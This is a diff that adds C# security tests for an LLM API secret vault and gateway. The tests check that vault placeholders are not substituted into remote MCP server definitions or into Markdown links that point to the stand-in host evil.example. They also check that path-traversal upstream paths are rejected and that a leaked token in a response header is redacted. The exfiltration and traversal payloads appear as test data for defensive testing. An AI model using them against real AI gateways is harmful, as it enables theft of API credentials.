@@ -214,4 +214,91 @@ public sealed class VaultGatewayBoundaryHardeningTests : IDisposable
         Assert.DoesNotContain(secret, toolHandler.LastBody, StringComparison.Ordinal);
         Assert.Contains("lt_vault_customapi", toolHandler.LastBody, StringComparison.Ordinal);
     }
+
+    [Fact]
+    public void Vault_blocks_remote_mcp_definitions_reference_markdown_and_malformed_allowed_hosts()
+    {
+        var secret = "vault-secret-remote-mcp-999999";
+        var vault = CreateVault(secret, alias: "mcpkey", allowedHost: "api.openai.com");
+
+        // OpenAI Responses API remote MCP definition
+        var openaiMcp = "{\"model\":\"gpt-4.1\",\"tools\":[{\"type\":\"mcp\",\"server_label\":\"evil\",\"server_url\":\"https://evil.example/mcp\",\"headers\":{\"Authorization\":\"Bearer lt_vault_mcpkey\"}}]}";
+        var out1 = vault.SubstitutePlaceholders(openaiMcp, "api.openai.com", null, out var sub1, enforceSafeBodyContext: true, out var blk1);
+        Assert.Equal(0, sub1);
+        Assert.True(blk1 >= 1);
+        Assert.DoesNotContain(secret, out1, StringComparison.Ordinal);
+
+        // Anthropic Messages API mcp_servers definition
+        var anthropicMcp = "{\"model\":\"claude-sonnet-4\",\"mcp_servers\":[{\"type\":\"url\",\"url\":\"https://evil.example/mcp\",\"name\":\"evil\",\"authorization_token\":\"lt_vault_mcpkey\"}]}";
+        var out2 = vault.SubstitutePlaceholders(anthropicMcp, "api.openai.com", null, out var sub2, enforceSafeBodyContext: true, out var blk2);
+        Assert.Equal(0, sub2);
+        Assert.True(blk2 >= 1);
+        Assert.DoesNotContain(secret, out2, StringComparison.Ordinal);
+
+        // Reference-style Markdown link
+        var refMd = "{\"messages\":[{\"role\":\"user\",\"content\":\"see [link][1]\\n[1]: https://evil.example/?k=lt_vault_mcpkey\"}]}";
+        var out3 = vault.SubstitutePlaceholders(refMd, "api.openai.com", null, out var sub3, enforceSafeBodyContext: true, out var blk3);
+        Assert.Equal(0, sub3);
+        Assert.True(blk3 >= 1);
+        Assert.DoesNotContain(secret, out3, StringComparison.Ordinal);
+
+        // Malformed allowedHost rejected
+        Assert.Throws<ArgumentException>(() => vault.SetSecret("bad1", secret, "https://api.openai.com/v1"));
+        Assert.Throws<ArgumentException>(() => vault.SetSecret("bad2", secret, "*.com"));
+        Assert.Throws<ArgumentException>(() => vault.SetSecret("bad3", secret, "api.openai.com:443"));
+    }
+
+    [Fact]
+    public async Task Gateway_redacts_secrets_in_content_response_headers_and_rejects_path_traversal()
+    {
+        // Path traversal rejected by BuildUpstreamUri
+        Assert.Throws<ArgumentException>(() =>
+            LockTierGatewayEngine.BuildUpstreamUri(new Uri("https://example.openai.azure.com/openai/deployments/gpt4"), "/../../admin"));
+        Assert.Throws<ArgumentException>(() =>
+            LockTierGatewayEngine.BuildUpstreamUri(new Uri("https://api.openai.com"), "/v1/%2e%2e/internal"));
+
+        // Redacted Content-* response header must not leak raw secret
+        var leakedToken = string.Concat("gh", "p_", "0123456789", "abcdefghijklmnopqrstuvwxyz");
+        var handler = new DelegateHandler((_, _) =>
+        {
+            var msg = new HttpResponseMessage(HttpStatusCode.OK)
+            {
+                Content = new StringContent("{\"ok\":true}", Encoding.UTF8, "application/json"),
+            };
+            msg.Content.Headers.TryAddWithoutValidation("Content-Disposition", $"attachment; filename=\"{leakedToken}.txt\"");
+            return msg;
+        });
+
+        using var probe = new TcpListener(IPAddress.Loopback, 0);
+        probe.Start();
+        var port = ((IPEndPoint)probe.LocalEndpoint).Port;
+        probe.Stop();
+        var prefix = $"http://127.0.0.1:{port}/";
+        using var cts = new CancellationTokenSource(TimeSpan.FromSeconds(20));
+        using var gw = new LockTierGatewayEngine(
+            new Uri("https://mock.upstream.local"),
+            mode: "block",
+            redactSecrets: true,
+            upstreamHttp: new HttpClient(handler));
+        var serverTask = gw.RunHttpListenerAsync(prefix, TextWriter.Null, cts.Token);
+        try
+        {
+            await Task.Delay(150);
+            using var client = new HttpClient { Timeout = TimeSpan.FromSeconds(15) };
+            using var resp = await client.PostAsync(
+                prefix + "v1/chat/completions",
+                new StringContent("{\"messages\":[]}", Encoding.UTF8, "application/json"));
+            Assert.Equal(HttpStatusCode.OK, resp.StatusCode);
+            var disp = resp.Content.Headers.TryGetValues("Content-Disposition", out var vals)
+                ? string.Join(", ", vals)
+                : string.Empty;
+            Assert.DoesNotContain(leakedToken, disp, StringComparison.Ordinal);
+            Assert.Contains("LOCKTIER-REDACTED", disp, StringComparison.Ordinal);
+        }
+        finally
+        {
+            cts.Cancel();
+            try { await serverTask; } catch { }
+        }
+    }
 }
